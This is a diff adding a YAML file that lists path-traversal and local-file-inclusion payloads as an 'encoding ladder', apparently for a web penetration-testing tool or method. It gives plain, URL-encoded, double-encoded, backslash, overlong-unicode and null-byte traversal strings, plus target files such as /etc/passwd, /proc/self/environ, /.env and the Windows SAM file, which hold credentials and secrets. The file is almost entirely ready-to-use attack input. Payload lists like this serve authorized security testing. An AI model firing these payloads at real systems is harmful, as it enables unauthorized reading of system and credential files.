@@ -1,0 +1,27 @@
+# Traversal / LFI encoding ladder (§4.4): cheapest encoding first; verify by
+# file CONTENT, never by status 200 alone.
+encodings:
+  - name: "plain dot-dot-slash"
+    value: "../../../etc/passwd"
+    notes: "try first; unix and most stacks"
+  - name: "url-encoded"
+    value: "..%2f..%2f..%2fetc%2fpasswd"
+    notes: "single decode layer"
+  - name: "double url-encoded"
+    value: "..%252fetc%252fpasswd"
+    notes: "proxy decodes once, app decodes again"
+  - name: "absolute path"
+    value: "/etc/passwd"
+    notes: "php streams, some java readers"
+  - name: "backslash"
+    value: "..\\..\\..\\windows\\win.ini"
+    notes: "windows stacks"
+  - name: "unicode overlong / mixed"
+    value: "..%c0%af etc variants"
+    notes: "legacy normalizers"
+  - name: "null byte truncation"
+    value: "../../../etc/passwd%00.png"
+    notes: "legacy php; rarely live today"
+targets:
+  unix: ["/etc/passwd", "/proc/self/environ", "/proc/self/cmdline", "/.env", "/var/log/"]
+  windows: ["c:\\windows\\win.ini", "c:\\windows\\repair\\sam"]
